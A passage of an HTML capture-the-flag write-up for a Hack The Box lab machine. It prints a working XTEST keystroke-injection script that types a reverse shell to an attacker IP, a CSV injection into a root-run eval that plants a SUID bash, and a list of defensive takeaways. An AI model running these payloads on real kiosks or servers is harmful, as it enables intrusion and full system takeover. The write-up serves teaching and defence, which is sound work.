+  <div class="note d"><span class="t">☠ GOTCHA — WRONG WINDOW</span>The <strong>pty.spawn / stty raw -echo</strong> stabilization belongs in the <strong>nc session</strong>. Run it on your Kali prompt and you blind your own terminal — recover with <strong>exit</strong> then <strong>stty sane</strong> (typed blind) or <strong>reset</strong>.</div>
+</section>
+
+<section id="s04" class="c-rd reveal">
+  <div class="phase"><span class="hex">0x04</span><h2>X11 XTEST PIVOT</h2><span class="pill">xhost + · synthetic keystrokes</span><small>THE KIOSK DESKTOP IS A KEYBOARD YOU OWN</small></div>
+  <p>Process enum from the postgres shell reveals a live graphical session: Xorg on <strong>:0</strong>, Openbox + Firefox kiosk owned by <strong>dutyfree-kiosk</strong>. The X socket is world-reachable and <strong>xhost +</strong> disables access control — any local process can type into that desktop.</p>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> postgres@dutyfree-kiosk7:/tmp</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>ps aux | grep -E 'Xorg|openbox|firefox' | grep -v grep</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>Xorg :0 · openbox (dutyfree-kiosk) · firefox --kiosk</code></div>
+      <div class="ln"><span class="pc">$</span><code>ls -la /tmp/.X11-unix/ &amp;&amp; xhost +</code><button class="cpy">COPY</button></div>
+      <div class="ln o warn"><code>access control disabled   ← every local process may now drive the desktop</code></div>
+      <div class="ln"><span class="pc">$</span><code>DISPLAY=:0 python3 -c "from Xlib import display; d=display.Display(); print('[+] X11 access OK')"</code><button class="cpy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound — xtest_keys.py</span>
+      <span class="tools"><button class="cpy" data-copyall="#xtestsrc" data-label="COPY ALL">COPY ALL</button><button class="cpy" data-dlpy="#xtestsrc" data-file="xtest_keys.py" data-label="⬇ .PY">⬇ .PY</button></span>
+    </div>
+<pre class="src" id="xtestsrc">#!/usr/bin/env python3
+import time
+from Xlib import X, display, XK
+from Xlib.ext import xtest
+
+d = display.Display()
+PUNCT = {' ':'space','/':'slash','.':'period','_':'underscore','&gt;':'greater',
+ '&lt;':'less','-':'minus',':':'colon',';':'semicolon','=':'equal','+':'plus',
+ '*':'asterisk','&amp;':'ampersand','|':'bar',"'":'apostrophe','"':'quotedbl',
+ '$':'dollar','%':'percent','^':'asciicircum','~':'asciitilde','\\':'backslash',
+ '!':'exclam','@':'at','#':'numbersign','(':'parenleft',')':'parenright',
+ '{':'braceleft','}':'braceright','?':'question',',':'comma'}
+
+def keysym_for(ch):
+    return XK.string_to_keysym(PUNCT.get(ch, ch))
+
+def send_key(kc, down=True):
+    if kc == 0: return
+    xtest.fake_input(d, X.KeyPress if down else X.KeyRelease, kc)
+    d.sync()
+
+def kc(name):
+    return d.keysym_to_keycode(XK.string_to_keysym(name))
+
+def press_combo(*names):
+    codes = [kc(n) for n in names]
+    for c in codes: send_key(c, True)
+    time.sleep(0.1)
+    for c in reversed(codes): send_key(c, False)
+
+def type_string(s):
+    shift_chars = set('!@#$%^&amp;*()_+{}|:"&lt;&gt;?~')
+    for ch in s:
+        if ch == "\n":
+            send_key(kc("Return"), True); send_key(kc("Return"), False)
+            time.sleep(0.05); continue
+        keycode = d.keysym_to_keycode(keysym_for(ch))
+        shift = ch.isupper() or ch in shift_chars
+        if shift: send_key(kc("Shift_L"), True)
+        send_key(keycode, True); send_key(keycode, False)
+        if shift: send_key(kc("Shift_L"), False)
+        time.sleep(0.03)
+
+def find_xterm(win):
+    try:
+        cls = win.get_wm_class() or ()
+        if any('xterm' in c.lower() for c in cls): return win
+    except Exception: pass
+    try:
+        for child in win.query_tree().children:
+            w = find_xterm(child)
+            if w: return w
+    except Exception: pass
+    return None
+
+if __name__ == "__main__":
+    press_combo("Control_L", "Alt_L", "t")   # Openbox rc.xml shortcut -&gt; xterm
+    time.sleep(2.5)
+    win = find_xterm(d.screen().root)
+    if win:
+        print(f"[+] xterm found: {hex(win.id)} - forcing focus")
+        win.configure(stack_mode=X.Above)
+        win.set_input_focus(X.RevertToParent, X.CurrentTime)
+        d.sync(); time.sleep(0.5)
+    else:
+        print("[!] xterm not found, typing blind")
+    type_string("bash -i &gt;&amp; /dev/tcp/10.10.15.147/4445 0&gt;&amp;1\n")
+    print("[+] done - check listener 4445")</pre>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>python3 -m http.server 8000</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>rlwrap nc -lvnp 4445          # T3</code><button class="cpy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> postgres@dutyfree-kiosk7:/tmp</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>cd /tmp &amp;&amp; wget http://10.10.15.147:8000/xtest_keys.py</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>DISPLAY=:0 python3 /tmp/xtest_keys.py</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>[+] xterm found: 0x2a00001 - forcing focus</code></div>
+      <div class="ln o"><code>[+] done - check listener 4445</code></div>
+    </div>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> dutyfree-kiosk@dutyfree-kiosk7:~</span></div>
+    <div class="tbody">
+      <div class="ln o dim"><code>connect to [10.10.15.147] from (UNKNOWN) [10.129.240.111] 47670</code></div>
+      <div class="ln"><span class="pc">$</span><code>cat ~/user.txt</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code><span class="redact">🔒 ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓</span>   ← USER FLAG ✅</code></div>
+    </div>
+  </div>
+  <div class="flagbox"><div class="fl">🚩 USER FLAG · dutyfree-kiosk</div><span class="redact">🔒 HTB{▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓}</span><div class="stamp">REDACTED</div></div>
+  <div class="notice">⚠ REDACTION NOTICE — flags render as redacted blocks; raw hashes are never published in public artifacts.</div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span><b>xhost +</b> removes X access control; <b>XTEST</b> synthesizes real keystrokes. Openbox's rc.xml maps <b>Ctrl+Alt+T → xterm</b>, the script walks the window tree for <b>WM_CLASS</b> and force-focuses it (the Firefox kiosk otherwise steals focus), then types the reverse shell character by character.</div>
+  <div class="note w"><span class="t">⚠ GOTCHA — 404 ON TRANSFER</span>Our first wget 404'd because the script was never saved on Kali. <strong>ls before you serve</strong> — the server root lies more often than the target does.</div>
+</section>
+
+<section id="s05" class="c-gd reveal">
+  <div class="phase"><span class="hex">0x05</span><h2>ROOT</h2><span class="pill">systemd path → eval CSV</span><small>A GROUP-WRITABLE FILE THAT ROOT EVALUATES</small></div>
+  <p>The kiosk user belongs to <strong>pos-ops</strong>, which group-writes <strong>/opt/vrs/data/duty-rates.csv</strong>. A systemd path unit watches it and fires <strong>vrs-duty-apply.service</strong> as root, whose script builds shell assignments with <code>eval "${tax_class}=${duty_pct}"</code> — first field unvalidated. Event-driven: the trigger fires the instant the file changes.</p>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> dutyfree-kiosk@dutyfree-kiosk7:~</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>id</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>groups: ... pos-ops</code></div>
+      <div class="ln"><span class="pc">$</span><code>ls -la /opt/vrs/data/duty-rates.csv</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>-rw-rw-r-- 1 root pos-ops   ← group-writable, root-consumed</code></div>
+      <div class="ln"><span class="pc">$</span><code>systemctl cat vrs-duty-apply.path vrs-duty-apply.service</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>cat /opt/vrs/bin/apply-duty-rates.sh   # locate the eval line</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>eval "${tax_class}=${duty_pct}"   ← first CSV field becomes shell code</code></div>
+    </div>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> dutyfree-kiosk@dutyfree-kiosk7:~</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>cat &gt; /opt/vrs/data/duty-rates.csv &lt;&lt; 'CSVEOF'
+SPIRITS,45,20
+WINE,25,20
+BEER,25,20
+SOFT_DRINKS,20,20
+SNACKS,20,20
+CONFECTIONERY,20,20
+WATER,0,0
+x=1;cat /root/root.txt &gt; /tmp/root_flag.txt;chmod 644 /tmp/root_flag.txt;cp /bin/bash /tmp/rb;chmod 4755 /tmp/rb;#,10,10
+CSVEOF</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>sleep 2; cat /tmp/root_flag.txt</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code><span class="redact">🔒 ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓</span>   ← ROOT FLAG ✅</code></div>
+      <div class="ln"><span class="pc">$</span><code>/tmp/rb -p; id</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>euid=0(root)   ← SUID root bash (-p preserves euid)</code></div>
+    </div>
+  </div>
+  <div class="flagbox root"><div class="fl">👑 ROOT FLAG · dutyfree-kiosk7 · uid=0</div><span class="redact">🔒 HTB{▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓}</span><div class="stamp">REDACTED</div></div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>eval sees <code>x=1;cat …;chmod …;cp …;#=10</code> — our first CSV field is shell code and the trailing <strong>#</strong> comments out the <strong>=10</strong> the script appends. Keeping the legitimate rows intact lets the rest of the import succeed quietly. The path unit is <b>event-driven</b>: no cron cycle to wait for.</div>
+</section>
+
+<section id="sE7" class="c-or reveal">
+  <div class="phase"><span class="hex">0xE7</span><h2>DEBUG LOG</h2><small>EVERY ERROR, DECODED</small></div>
+  <div class="ecard"><span class="eid">E1</span><code class="estr">409 {"detail":"no active checkout session","error":"CART_EMPTY"}</code><p class="efix">FIX: checkout not opened (GET /checkout/boarding-pass first) or already consumed — it's one-shot. Automate the full prime→fire cycle (bro2.py).</p></div>
+  <div class="ecard"><span class="eid">E2</span><code class="estr">first reverse shell died the moment verify returned / worker timed out</code><p class="efix">FIX: the shell rode on the hanging HTTP request. Detach with setsid + &amp; + redirected stdio so COPY returns immediately.</p></div>
+  <div class="ecard"><span class="eid">E3</span><code class="estr">local Kali terminal went blind (no echo) after running stabilization</code><p class="efix">FIX: pty.spawn / stty raw -echo belong in the nc window. Recover your own terminal with exit then stty sane (typed blind) or reset.</p></div>
+  <div class="ecard"><span class="eid">E4</span><code class="estr">wget: 404 Not Found — xtest_keys.py</code><p class="efix">FIX: the script was never saved on Kali, so the server had nothing to serve. ls before serving; verify with curl -sI.</p></div>
+  <div class="ecard"><span class="eid">E5</span><code class="estr">[4] BCBP len=… conditional=…  !! TOO LONG</code><p class="efix">FIX: 2-hex size field caps the conditional section at 255 bytes. Base64 the revshell; final payload used 184.</p></div>
+  <div class="ecard"><span class="eid">E6</span><code class="estr">409 CART_EMPTY again after re-visiting / mid-flow</code><p class="efix">FIX: GET / wipes the session cookie (Max-Age=0). Never re-hit the root page with the same jar mid-exploit.</p></div>
+  <div class="ecard"><span class="eid">E7</span><code class="estr">garbled prompt redraws like "&lt;ain$" after upgrading the shell</code><p class="efix">FIX: cosmetic rlwrap + pty echo artifacts. Ignore them — or re-run export TERM/SHELL after fg.</p></div>
+</section>
+
+<section id="s0P" class="c-cy reveal">
+  <div class="phase"><span class="hex" style="background:var(--cyan);box-shadow:0 0 10px rgba(0,229,255,.5)">0x0P</span><h2>OPSEC / CLEANUP</h2><small>LEAVE THE KIOSK SELLING SNACKS</small></div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> root@dutyfree-kiosk7</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>rm -f /tmp/root_flag.txt /tmp/rb /tmp/xtest_keys.py</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>printf 'SPIRITS,45,20\nWINE,25,20\nBEER,25,20\nSOFT_DRINKS,20,20\nSNACKS,20,20\nCONFECTIONERY,20,20\nWATER,0,0\n' &gt; /opt/vrs/data/duty-rates.csv</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>xhost -   # re-enable X access control</code><button class="cpy">COPY</button></div>
+    </div>
+  </div>
+  <ul class="scope">
+    <li>All techniques executed against an <strong>authorized Hack The Box lab instance</strong> (10.129.240.111) only — never production kiosks or POS systems.</li>
+    <li>Restore the CSV and drop the SUID bash: a leftover <strong>/tmp/rb</strong> is a root backdoor for whoever lands next.</li>
+    <li>Never reuse stale writeup IPs; yours are <strong>10.129.240.111 / 10.10.15.147</strong>.</li>
+    <li>Flags stay redacted in public artifacts; the X11 pivot leaves desktop artifacts — clean window history where possible.</li>
+  </ul>
+</section>
+
+<section id="sFF" class="c-pu reveal">
+  <div class="phase"><span class="hex">0xFF</span><h2>INTEL / TAKEAWAYS</h2><small>THE PLAYBOOK</small></div>
+  <ol class="tk">
+    <li><b>Parameterize every SQL statement</b> — including audit/logging paths. The injection lived in an INSERT nobody thought of as a query.</li>
+    <li><b>Never grant pg_execute_server_program to app roles.</b> COPY TO PROGRAM turns one quote into host compromise.</li>
+    <li><b>Isolate graphical sessions.</b> No xhost +; service accounts must never reach interactive desktops — XTEST is free keystroke injection.</li>
+    <li><b>Never eval data from lower-trust sources.</b> Parse CSV fields as data with strict allowlists; the first field became shell code.</li>
+    <li><b>Files consumed by privileged services must not be group-writable.</b> Audit systemd path units and sandbox the services they trigger.</li>
+    <li><b>Return generic errors.</b> Verbose PostgreSQL syntax errors handed us injection confirmation for free.</li>
+    <li><b>Automate stateful workflows.</b> One-shot checkouts punish manual replays — script the prime→fire cycle and the 409s disappear.</li>
+    <li><b>Non-interactive beats interactive on fragile shells</b> — and detach anything that must outlive its parent request.</li>
+  </ol>
+</section>
+
+</main>
+</div>
+
+<footer>
+<pre>  ██████╗  ██████╗ 
+ ██╔════╝ ██╔════╝ 
+ ██║  ███╗██║  ███╗
+ ██║   ██║██║   ██║
+ ╚██████╔╝╚██████╔╝
+  ╚═════╝  ╚═════╝ </pre>
+  <p>DUTYBOUND → ROOT // AERO S12W5 CLEARED // AUTHORIZED LAB INSTANCE ONLY</p>
+  <p>WRITEUP BY <b>C1PH3R5T0RM</b> · AFFILIATED WITH <span class="cy">SudoC4T</span></p>
+  <p>STAY STEALTHY. STAY CURIOUS. 🏴</p>
+</footer>
+</div>
+
+<div id="fx" class="closed" role="region" aria-label="FX calibration console">
+  <header id="fxhead">⚙ FX CALIBRATION <span>▸</span></header>
+  <div class="body">
+    <label>RAIN SPEED <input type="range" id="fxSpeed" min="20" max="120" step="5"></label>
+    <label>RAIN DENSITY <input type="range" id="fxDens" min="10" max="24" step="2"></label>
+    <label>SCANLINES <input type="checkbox" id="fxScan"></label>
+    <label>FLICKER <input type="checkbox" id="fxFlick"></label>
+    <label>GLOW <input type="checkbox" id="fxGlow"></label>
+  </div>
+</div>
+<button id="top" title="Back to top" aria-label="Back to top">↑</button>
+
+<script>
+(function(){
+"use strict";
+var RM = window.matchMedia && matchMedia('(prefers-reduced-motion: reduce)').matches;
+var FX;
+try{ FX = JSON.parse(localStorage.getItem('c1_fx_v1')) || {}; }catch(e){ FX = {}; }
+FX.speed = +FX.speed || 55; FX.dens = +FX.dens || 16;
+FX.scan = FX.scan !== false; FX.flick = FX.flick !== false; FX.glow = FX.glow !== false;
+function saveFX(){ try{ localStorage.setItem('c1_fx_v1', JSON.stringify(FX)); }catch(e){} }
+var cv = document.getElementById('rain'), cx = cv.getContext('2d'), timer = null, cols, drops, W, H;
+var GL = 'アカサタナハマヤラワ0123456789ABCDEF#$%&*<>';
+function sizeRain(){ W = cv.width = innerWidth; H = cv.height = innerHeight; cols = Math.floor(W/FX.dens); drops = []; for(var i=0;i<cols;i++) drops[i] = Math.random()*-40; }
+function drawRain(){
+  cx.fillStyle = 'rgba(4,6,10,.09)'; cx.fillRect(0,0,W,H);
+  cx.fillStyle = '#39ff14'; cx.font = FX.dens + 'px monospace';
+  for(var i=0;i<cols;i++){
+    var ch = GL[(Math.random()*GL.length)|0];
+    cx.fillText(ch, i*FX.dens, drops[i]*FX.dens);
+    if(drops[i]*FX.dens > H && Math.random() > .975) drops[i] = 0;
+    drops[i]++;
+  }
+}
+function startRain(){ if(timer) clearInterval(timer); if(RM){ sizeRain(); drawRain(); return; } sizeRain(); timer = setInterval(drawRain, FX.speed); }
+function applyFX(){
+  document.getElementById('crt').style.display = FX.scan ? '' : 'none';
+  document.body.classList.toggle('noflick', !FX.flick);
+  document.body.classList.toggle('noglow', !FX.glow);
+  startRain();
+}
+addEventListener('resize', function(){ sizeRain(); });
+var fx = document.getElementById('fx');
+document.getElementById('fxhead').addEventListener('click', function(){ fx.classList.toggle('closed'); });
+document.getElementById('fxbtn').addEventListener('click', function(){ fx.classList.toggle('closed'); });
+function bind(id, key, isBool){
+  var el = document.getElementById(id);
+  if(isBool){ el.checked = FX[key]; el.addEventListener('change', function(){ FX[key] = el.checked; saveFX(); applyFX(); }); }
+  else{ el.value = FX[key]; el.addEventListener('input', function(){ FX[key] = +el.value; saveFX(); applyFX(); }); }
+}
+bind('fxSpeed','speed'); bind('fxDens','dens'); bind('fxScan','scan',true); bind('fxFlick','flick',true); bind('fxGlow','glow',true);
+applyFX();
+var PH = [
+  '> bcbp sqli → copy to program → x11 xtest → systemd csv eval → root',
+  '> one-shot checkouts: prime → fire → repeat',
+  '> the kiosk desktop is a keyboard you own',
+  '> stay stealthy. stay curious. 🏴'
+];
+var tw = document.getElementById('tw');
+if(RM){ tw.textContent = PH[0]; }
+else{
+  var pi=0, ci=0, del=false;
+  (function tick(){
+    var s = PH[pi];
+    ci += del ? -1 : 1;
+    tw.textContent = s.slice(0, ci);
+    var d = del ? 22 : 42;
+    if(!del && ci === s.length){ d = 1600; del = true; }
+    else if(del && ci === 0){ del = false; pi = (pi+1) % PH.length; d = 350; }
+    setTimeout(tick, d);
+  })();
+}
+var done = false;
+function firePwn(){
+  if(done) return; done = true;
+  var f = document.getElementById('fill'), p = document.getElementById('pct');
+  if(RM){ f.style.width = '100%'; p.textContent = '100'; return; }
+  f.style.width = '100%';
+  var n = 0, iv = setInterval(function(){ n++; p.textContent = n; if(n >= 100) clearInterval(iv); }, 24);
+}
+if('IntersectionObserver' in window){
+  new IntersectionObserver(function(en,ob){ en.forEach(function(e){ if(e.isIntersecting){ firePwn(); ob.disconnect(); } }); }, {threshold:.4})
+    .observe(document.getElementById('pwnwrap'));
+}else{ firePwn(); }
+var revs = document.querySelectorAll('.reveal');
+if(RM || !('IntersectionObserver' in window)){ Array.prototype.forEach.call(revs, function(r){ r.classList.add('in'); }); }
+else{
+  var io = new IntersectionObserver(function(en){ en.forEach(function(e){ if(e.isIntersecting){ e.target.classList.add('in'); io.unobserve(e.target); } }); }, {threshold:.12});
+  Array.prototype.forEach.call(revs, function(r){ io.observe(r); });
+}
+var secs = ['s00','s01','s02','s03','s04','s05','sE7','s0P','sFF'].map(function(id){ return document.getElementById(id); });
+var links = document.querySelectorAll('a[data-spy]');
+var topBtn = document.getElementById('top');
+function onScroll(){
+  var h = document.documentElement;
+  var max = h.scrollHeight - h.clientHeight;
+  document.getElementById('prog').style.width = (max > 0 ? (h.scrollTop / max) * 100 : 0) + '%';
+  topBtn.classList.toggle('show', h.scrollTop > 600);
+  var y = h.scrollTop + 130, cur = secs[0].id;
+  for(var i=0;i<secs.length;i++){ if(secs[i].offsetTop <= y) cur = secs[i].id; }
+  Array.prototype.forEach.call(links, function(a){ a.classList.toggle('on', a.getAttribute('data-spy') === cur); });
+}
+addEventListener('scroll', onScroll, {passive:true}); onScroll();
+topBtn.addEventListener('click', function(){ scrollTo({top:0, behavior: RM ? 'auto' : 'smooth'}); });
+function copyText(t){
+  if(navigator.clipboard && window.isSecureContext) return navigator.clipboard.writeText(t);
+  return new Promise(function(res, rej){
+    var ta = document.createElement('textarea');
+    ta.value = t; ta.style.position = 'fixed'; ta.style.opacity = '0';
+    document.body.appendChild(ta); ta.select();
+    try{ document.execCommand('copy') ? res() : rej(new Error('exec')); }
+    catch(e){ rej(e); } finally{ ta.remove(); }
+  });
+}
+function flash(btn, ok){
+  var lbl = btn.getAttribute('data-label') || 'COPY';
+  btn.textContent = ok ? 'COPIED' : 'FAILED';
+  btn.classList.toggle('ok', ok); btn.classList.toggle('err', !ok);
+  setTimeout(function(){ btn.textContent = lbl; btn.classList.remove('ok','err'); }, 1200);
+}
+Array.prototype.forEach.call(document.querySelectorAll('.ln .cpy'), function(btn){
+  btn.setAttribute('data-label','COPY');
+  btn.addEventListener('click', function(){
+    var code = btn.parentNode.querySelector('code');
+    copyText(code.textContent).then(function(){ flash(btn, true); }, function(){ flash(btn, false); });
+  });
+});
+Array.prototype.forEach.call(document.querySelectorAll('[data-copyall]'), function(btn){
+  btn.addEventListener('click', function(){
+    var src = document.querySelector(btn.getAttribute('data-copyall'));
+    copyText(src.textContent).then(function(){ flash(btn, true); }, function(){ flash(btn, false); });
+  });
+});
+function dl(text, name, type){
+  var a = document.createElement('a');
+  a.href = URL.createObjectURL(new Blob([text], {type:type}));
+  a.download = name; document.body.appendChild(a); a.click();
+  setTimeout(function(){ URL.revokeObjectURL(a.href); a.remove(); }, 400);
+}
+Array.prototype.forEach.call(document.querySelectorAll('[data-dlpy]'), function(btn){
+  btn.addEventListener('click', function(){
+    var src = document.querySelector(btn.getAttribute('data-dlpy'));
+    dl(src.textContent, btn.getAttribute('data-file'), 'text/x-python');
+  });
+});
+document.getElementById('dlhtml').addEventListener('click', function(){
+  dl('<!DOCTYPE html>\n' + document.documentElement.outerHTML, 'dutybound-writeup.html', 'text/html');
+});
+})();
+</script>
+</body>
+</html>
